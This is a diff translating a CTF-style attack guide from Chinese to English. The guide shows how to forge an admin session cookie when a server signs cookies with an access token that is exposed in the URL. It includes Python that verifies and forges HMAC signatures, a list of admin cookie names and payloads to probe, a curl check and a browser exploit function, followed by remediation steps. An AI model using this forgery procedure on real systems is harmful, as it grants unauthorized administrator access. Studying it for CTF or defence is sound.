@@ -1,59 +1,59 @@
-# Cookie HMAC 密钥复用 → 后台认证绕过
+# Cookie HMAC key reuse → admin authentication bypass
 
-> 当服务端将 URL 中公开的 access token 同时用作 Cookie 签名密钥，且后台直接信任 Cookie payload 中的声明字段时，可伪造管理员身份。
+> When the server reuses a publicly visible URL access token as the Cookie signing key, and the admin panel trusts claim fields inside the Cookie payload directly, an attacker can forge an administrator identity.
 
 ---
 
-## 适用场景
+## When this applies
 
-- 目标为 Web 应用，URL 路径中包含 `access_token` / `token` / `key` 等参数
-- 响应头设置了签名 Cookie（如 `student_gate=<payload>.<signature>`）
-- 存在多个签名 Cookie（学生端 + 管理端）共用一个密钥的可能
-- 后台 Cookie payload 中包含客户端可控的权限声明（如 `{"admin":true}`）
+- The target is a web application whose URL path carries an `access_token` / `token` / `key` parameter
+- Responses set a signed Cookie (e.g. `student_gate=<payload>.<signature>`)
+- Several signed Cookies (student side + admin side) may share one key
+- The admin Cookie payload carries a client-controlled privilege claim (e.g. `{"admin":true}`)
 
-## 关键词
+## Keywords
 
-- HMAC key reuse / 签名密钥复用
-- Known-key session forgery / 已知密钥会话伪造
-- Client-side claims-based auth / 客户端声明式权限
-- Cookie signature bypass / Cookie 签名绕过
+- HMAC key reuse
+- Known-key session forgery
+- Client-side claims-based auth
+- Cookie signature bypass
 
-## 攻击流程
+## Attack flow
 
-### Step 1：从 URL 提取 access token
+### Step 1: extract the access token from the URL
 
-入口 URL 中通常可见：
+The entry URL usually exposes it:
 
 ```
 /access/blD4QO5On1O7G3M47ZxE4u93Qw4dr1ra
 ```
 
-提取 token：
+Extract the token:
 
 ```
 blD4QO5On1O7G3M47ZxE4u93Qw4dr1ra
 ```
 
-### Step 2：观察 student_gate Cookie
+### Step 2: observe the student_gate Cookie
 
-访问入口，响应头会设置签名 Cookie。格式通常为：
+Hitting the entry sets a signed Cookie in the response headers. The format is usually:
 
 ```
 Set-Cookie: <name>=<base64url(payload)>.<base64url(signature)>
 ```
 
-解码 payload 确认内容结构。
+Decode the payload to confirm its structure.
 
-### Step 3：验证签名算法
+### Step 3: verify the signing algorithm
 
-用已知的 access token 作为 HMAC key，尝试重现签名：
+Use the known access token as the HMAC key and try to reproduce the signature:
 
 ```python
 import hmac, hashlib, base64
 
-access_token = "从URL提取的token"
-payload_b64 = "从Cookie提取的payload部分"
-expected_sig = "从Cookie提取的签名部分"
+access_token = "token extracted from the URL"
+payload_b64 = "payload part extracted from the Cookie"
+expected_sig = "signature part extracted from the Cookie"
 
 def b64url(data: bytes) -> str:
     return base64.urlsafe_b64encode(data).decode().rstrip("=")
@@ -64,14 +64,14 @@ computed = b64url(hmac.new(
     hashlib.sha256
 ).digest())
 
-print("匹配" if computed == expected_sig else "不匹配")
+print("match" if computed == expected_sig else "no match")
 ```
 
-如果匹配 → 确认 `access token 就是 HMAC key`。
+A match confirms that `the access token is the HMAC key`.
 
-### Step 4：猜测管理端 Cookie 名称和 payload 结构
+### Step 4: guess the admin Cookie name and payload shape
 
-常见的管理端 Cookie 名称：
+Common admin Cookie names:
 
 - `admin_session`
 - `admin_token`
@@ -79,7 +79,7 @@ print("匹配" if computed == expected_sig else "不匹配")
 - `manage_token`
 - `backstage_session`
 
-Payload 结构试探方向（逐一尝试，直到命中 200）：
+Payload shapes to probe (try them one by one until a 200 comes back):
 
 ```json
 {"admin":true}
@@ -92,12 +92,12 @@ Payload 结构试探方向（逐一尝试，直到命中 200）：
 {"type":"admin"}
 ```
 
-### Step 5：伪造管理端 Cookie
+### Step 5: forge the admin Cookie
 
 ```python
 import hmac, hashlib, json, base64
 
-access_token = "已知的token"
+access_token = "the known token"
 payload = {"admin": True}
 
 def b64url(data: bytes) -> str:
@@ -112,15 +112,15 @@ cookie = f"admin_session={payload_b64}.{sig}"
 print(cookie)
 ```
 
-### Step 6：验证后台权限
+### Step 6: verify admin privileges
 
 ```bash
-curl -k -H "Cookie: <上一步得到的cookie>" https://target/api/admin/me
+curl -k -H "Cookie: <cookie from the previous step>" https://target/api/admin/me
 ```
 
-返回 `{"admin":true}` 或 200 + 管理员数据则成功。
+A response of `{"admin":true}`, or 200 with admin data, means success.
 
-## 浏览器复现
+## Browser reproduction
 
 ```javascript
 async function exploit() {
@@ -138,20 +138,20 @@ async function exploit() {
 exploit();
 ```
 
-## 修复方案
+## Remediation
 
-1. 使用服务端独立密钥签名 Cookie，不和 URL token 共用
-2. 后台权限基于服务端 session，而非客户端 Cookie payload 声明
-3. 不同角色使用不同签名密钥
-4. Cookie 中加入 `iat` / `exp` / `typ` 等声明并校验
-5. 静默处理签名解析异常（失败返回 401，不返回 500）
+1. Sign Cookies with a dedicated server-side key that is never shared with URL tokens
+2. Base admin privileges on a server-side session, never on client Cookie payload claims
+3. Use a different signing key per role
+4. Include `iat` / `exp` / `typ` claims in the Cookie and validate them
+5. Handle signature parse failures quietly (return 401, never 500)
 
-## 相关案例
+## Related cases
 
-- class.pangbaoba.me CTF 靶场后台绕过（student_gate 与 admin_session 共用 access token 作为 HMAC key，`{"admin":true}` 直接获得管理员权限）
+- class.pangbaoba.me CTF range admin bypass (student_gate and admin_session shared the access token as the HMAC key, and `{"admin":true}` granted admin directly)
 
-## 关联技能
+## Related skills
 
-- `CTF-Sandbox-Orchestrator/competition-web-runtime/SKILL.md` — Web 运行时分析
-- `CTF-Sandbox-Orchestrator/competition-jwt-claim-confusion/SKILL.md` — 类似 token 声明混淆
-- `reverse-engineering/languages-platforms.md` — JWT / OAuth 相关
+- `CTF-Sandbox-Orchestrator/competition-web-runtime/SKILL.md` — web runtime analysis
+- `CTF-Sandbox-Orchestrator/competition-jwt-claim-confusion/SKILL.md` — similar token claim confusion
+- `reverse-engineering/languages-platforms.md` — JWT / OAuth references
